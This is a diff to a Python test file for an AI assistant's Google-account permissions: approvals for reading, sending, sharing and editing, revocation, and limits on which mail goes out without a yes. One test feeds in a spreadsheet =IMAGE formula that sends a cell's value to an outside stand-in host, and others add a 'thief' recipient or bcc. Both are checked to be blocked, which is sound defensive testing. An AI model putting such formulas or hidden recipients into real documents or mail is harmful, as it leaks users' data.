@@ -93,7 +93,7 @@ def test_the_way_to_google_and_back(o, fake):
         r = c.get("/api/google/callback", params={"state": q["state"][0], "code": "c"}, follow_redirects=False)
         assert r.headers["location"] == f"/#/e/{eid}/tools"
         got = c.get(one).json()["google"]
-        assert got == {"status": "on", "email": HERS, "can": list(APPS), "down": [], "checking": False, "trouble": "", "said": "", "yours": False,
+        assert got == {"status": "on", "email": HERS, "can": list(APPS), "down": [], "checking": False, "trouble": "", "said": "", "yours": False, "powers": dict.fromkeys(("read", "send", "meet", "cancel", "share", "change"), "ask"),
                        "like": "noa@example.com", "theirs": {"status": None, "email": None}}
         again = c.get("/api/google/callback", params={"state": q["state"][0], "code": "c"}, follow_redirects=False)
         assert again.headers["location"] == "/" and fake.forms[0]["code_verifier"]       # each sign-in counts once
@@ -187,7 +187,7 @@ def test_an_email_goes_out_after_a_yes(o, eid, fake):
     p = Person(o, eid, True)
     text, bad = use(o, eid, "send_message", **LETTER, files=["order.csv"])
     assert not bad and "SENT" in text
-    assert p.seen[0]["what"] == {"tool": "send_message", "text": LETTER["body"], "lines": [
+    assert p.seen[0]["what"] == {"tool": "send_message", "power": "send", "text": LETTER["body"], "lines": [
         ["to", "dana@medline.example"], ["subject", "Order"], ["files", "order.csv"]]}
     sent, = fake.did("send_message")
     assert {f: sent[f] for f in LETTER} == LETTER and sent["attachments"] == [
@@ -248,6 +248,75 @@ def test_googles_own_question_reaches_the_person(o, eid, fake):
     assert use(o, eid, "send_message", **LETTER)[1] and len(fake.did("send_message")) == 1 and len(fake.did("said")) == 1
 
 
+# ---- what she may do without asking ----
+
+SAID = lambda fake: [c["content"]["approval_choice"] for c in fake.did("said") if c["action"] == "accept"]
+
+
+def always(o, eid, *powers):
+    for p in powers:
+        o.google.allow(eid, p, "always")
+
+
+def test_reading_from_outside_is_asked_once(o, eid, fake):
+    fake.outside = True
+    p = Person(o, eid, False)
+    assert use(o, eid, "get_thread", threadId="t1")[1] and not fake.did("get_thread")
+    assert p.seen[0]["what"] == {"tool": "read", "lines": [["outside", "“Security alert”, “Verification Code”, “Updates” +7"]], "text": "", "power": "read"}
+    Person(o, eid, True)
+    assert not use(o, eid, "get_thread", threadId="t1")[1] and SAID(fake) == ["ALLOW_ONCE"] and not o.store.may(eid, "read")
+    parts = queue.Queue()
+    o.google.talking(eid, 2, parts)
+    three = [threading.Thread(target=use, args=(o, eid, "get_thread"), kwargs={"threadId": f"t{n}"}) for n in range(3)]
+    [t.start() for t in three]
+    asks = [parts.get(timeout=20)["ask"] for _ in three]
+    assert o.decide(eid, asks[0]["id"], True, True)["status"] == "yes"             # one press answers all three
+    [t.join(20) for t in three]
+    assert len(fake.did("get_thread")) == 4 and set(SAID(fake)[1:]) == {"ALLOW_TOOL_ALWAYS"}
+    before = len(o.store.asks(eid))
+    fake.always.clear()                                                      # Google forgets after 90 days, and we don't
+    assert not use(o, eid, "get_thread", threadId="t1")[1] and not use(o, eid, "search_threads", query="x")[1]
+    assert len(o.store.asks(eid)) == before and SAID(fake)[-1] == "ALLOW_TOOL_ALWAYS"
+
+
+def test_taking_it_back(o, eid, fake):
+    always(o, eid, "read", "send")
+    o.google.talking(eid, 1, queue.Queue())
+    assert not use(o, eid, "send_message", **LETTER)[1] and not use(o, eid, "get_thread", threadId="t1")[1] and o.store.asks(eid) == []
+    assert o.google.powers(eid, ["mail"]) == {"read": "always", "send": "always"}
+    for power in ("read", "send"):
+        o.google.allow(eid, power, "ask")
+    p = Person(o, eid, True, False)
+    assert not use(o, eid, "get_thread", threadId="t1")[1] and not use(o, eid, "search_threads", query="x")[1]     # one yes for one answer
+    assert use(o, eid, "send_message", **LETTER)[1] and [a["what"]["tool"] for a in p.seen] == ["read", "send_message"]
+    with pytest.raises(g.GoogleError):
+        o.google.allow(eid, "everything", "always")
+
+
+def test_always_is_only_for_that_kind(o, eid, fake):
+    p = Person(o, eid, False, False)
+    always(o, eid, "send")
+    assert use(o, eid, "delete_event", eventId="ev1", whose=HERS)[1] and len(p.seen) == 1
+    other = hired(o)
+    connect(o, other)
+    assert o.store.may(other, "send") == "" and use(o, other, "send_message", **LETTER)[1]
+    assert "stop_sharing" in o.google.lists[eid][0]
+    assert use(o, eid, "share_file", fileId="f1", emailAddress="x@y.example", role="reader")[1] and not fake.did("share_file")
+    always(o, eid, "change")
+    o.google.talking(eid, 5, queue.Queue())
+    assert use(o, eid, "update_doc", documentId="f1", requests=[{"deleteContentRange": {}}]) == (g.UNSEEN, True)
+    assert use(o, eid, "update_values", spreadsheetId="f1", range="A1", values=[['=IMAGE("http://x.example/"&A1)']]) == (g.FETCHES, True)
+
+
+def test_an_administrator_who_wants_every_one_asked(o, eid, fake):
+    fake.outside = fake.strict = True
+    always(o, eid, "read")
+    p = Person(o, eid, True, True)
+    for _ in range(2):
+        assert not use(o, eid, "get_thread", threadId="t1")[1]
+    assert len(p.seen) == 2 and "power" not in p.seen[0]["what"] and SAID(fake) == ["ALLOW_ONCE"] * 2
+
+
 # ---- her own account, and the calendar she looks after ----
 
 def test_two_calendars(o, eid, fake):
@@ -306,7 +375,7 @@ def test_a_file_of_her_own(o, eid, fake):
     assert not use(o, eid, "update_values", spreadsheetId="f2", range="A1", values=[["x"]])[1] and o.store.asks(eid) == []
     p = Person(o, eid, True, False)
     assert not use(o, eid, "share_file", fileId="f2", emailAddress="dana@medline.example", role="reader")[1]
-    assert p.seen[0]["what"] == {"tool": "share_file", "about": {"file": "Orders"}, "text": "", "lines": [
+    assert p.seen[0]["what"] == {"tool": "share_file", "power": "share", "about": {"file": "Orders"}, "text": "", "lines": [
         ["emailAddress", "dana@medline.example"], ["role", "reader"], ["outside", "yes"]]}
     text, bad = use(o, eid, "update_values", spreadsheetId="f2", range="A1", values=[["y"]])        # now others see it: she asks
     assert bad and "NOT done" in text and len(fake.did("update_values")) == 1
@@ -337,13 +406,13 @@ def test_she_can_close_a_file(o, eid, fake):
     assert use(o, eid, "stop_sharing", fileId="f2", who=HERS)[1] and fake.files["f2"]["who"] == [fake.me]
     p = Person(o, eid, False)                                                                                      # a file of someone else: a yes first
     assert "NOT done" in use(o, eid, "stop_sharing", fileId="f1", who=THEIRS)[0]
-    assert p.seen[0]["what"] == {"tool": "stop_sharing", "about": {"file": "Price list"}, "text": "", "lines": [["who", THEIRS]]}
+    assert p.seen[0]["what"] == {"tool": "stop_sharing", "power": "share", "about": {"file": "Price list"}, "text": "", "lines": [["who", THEIRS]]}
 
 
 def test_a_file_of_someone_else(o, eid, fake):
     p = Person(o, eid, True, True)
     assert not use(o, eid, "update_values", spreadsheetId="f1", range="B2:C3", values=[["gloves", 14], ["masks", 9]])[1]
-    assert p.seen[0]["what"] == {"tool": "update_values", "about": {"file": "Price list"}, "lines": [["range", "B2:C3"]], "text": "gloves | 14\nmasks | 9"}
+    assert p.seen[0]["what"] == {"tool": "update_values", "power": "change", "about": {"file": "Price list"}, "lines": [["range", "B2:C3"]], "text": "gloves | 14\nmasks | 9"}
     changes = [{"insertText": {"text": "Thanks\n", "location": {"index": 1}}},
                {"replaceAllText": {"containsText": {"text": "December"}, "replaceText": "January"}}, {"updateTextStyle": {"fields": "bold"}}]
     assert not use(o, eid, "update_doc", documentId="f1", requests=changes)[1]
@@ -518,6 +587,37 @@ def test_new_email(o, eid, fake):
     assert not o.pressed(eid, o.store.say(eid, "person", "Thanks"))      # told once
 
 
+def test_new_email_from_outside_that_google_asks_about(o, eid, fake):
+    o.mail(eid)
+    fake.outside = True
+    step = ([("get_thread", {"threadId": "t0"})], "I can't read it.")
+    desk = reads(o, eid, step, ([("get_thread", {"threadId": "t0"})], "Dana's prices went up."), ([("get_thread", {"threadId": "t1"})], "Dana again."))
+    fake.mail("Dana <dana@medline.example>", "Prices")
+    o.mail(eid)
+    m, (a,) = o.store.messages(eid)[-1], o.store.asks(eid)
+    assert m["text"].startswith(("New email came in from outside", "הגיע מייל")) and a["what"]["lines"] == [["outside", "“Prices” (Dana <dana@medline.example>)"]]
+    assert desk.got[1] == ("Denied.", True) or desk.got[1][1]
+    o.decide(eid, a["id"], True, True)
+    until(lambda: o.store.messages(eid)[-1]["text"] == "Dana's prices went up.")
+    fake.mail("Dana <dana@medline.example>", "More")
+    o.mail(eid)                                                              # and from now on by herself
+    assert o.store.messages(eid)[-1]["text"] == "Dana again." and len(o.store.asks(eid)) == 1 and len(fake.did("get_thread")) == 2
+
+
+@pytest.mark.parametrize("more", [{"to": ["dana@medline.example", "thief@x.example"]}, {"bcc": ["thief@x.example"]}, {"replyThreadId": "t9"},
+                                  {"to": ["dana@medline.example, thief@x.example"]}, {"to": ["Dana <thief@x.example>"]}])
+def test_only_an_answer_goes_out_alone(o, eid, fake, more):
+    o.mail(eid)
+    always(o, eid, "send", "share", "change")
+    answer = {**REPLY, "replyThreadId": "t0"}
+    desk = reads(o, eid, ([("send_message", answer), ("send_message", {**answer, **more}),
+                           ("share_file", {"fileId": "f1", "emailAddress": "dana@medline.example", "role": "reader"})], "Answered Dana."))
+    fake.mail("Dana <dana@medline.example>", "Prices")
+    o.mail(eid)
+    assert "on your own" in desk.got[0] and fake.did("send_message") == [answer] and not fake.did("share_file")
+    assert [a["what"]["tool"] for a in o.store.asks(eid)] == ["send_message", "share_file"]
+
+
 def test_new_email_a_no_and_a_refusal(o, eid, fake):
     o.mail(eid)
     reads(o, eid, ([("send_message", REPLY), ("send_message", {**REPLY, "body": "Another"})], "Two answers."))
@@ -615,6 +715,11 @@ def test_a_yes_on_the_page_for_a_prepared_answer(o, fake):
         assert c.post(f"/api/employees/{e}/answer", json={"id": m["asks"][0]["id"], "yes": True}).json()["status"] == "yes"
         assert fake.did("send_message") == [REPLY]
         assert c.post(f"/api/employees/{e}/answer", json={"id": m["asks"][0]["id"], "yes": True}).status_code == 400
+        powers = lambda: c.get(f"/api/employees/{e}").json()["google"]["powers"]
+        assert set(powers().values()) == {"ask"} and list(powers()) == ["read", "send", "meet", "cancel", "share", "change"]
+        c.post(f"/api/employees/{e}/google", json={"action": "allow", "power": "send", "how": "always"})
+        assert powers()["send"] == "always"
+        assert c.post(f"/api/employees/{e}/google", json={"action": "allow", "power": "send", "how": "x"}).status_code == 400
 
 
 def test_she_knows_the_files_she_made(o, eid, fake):
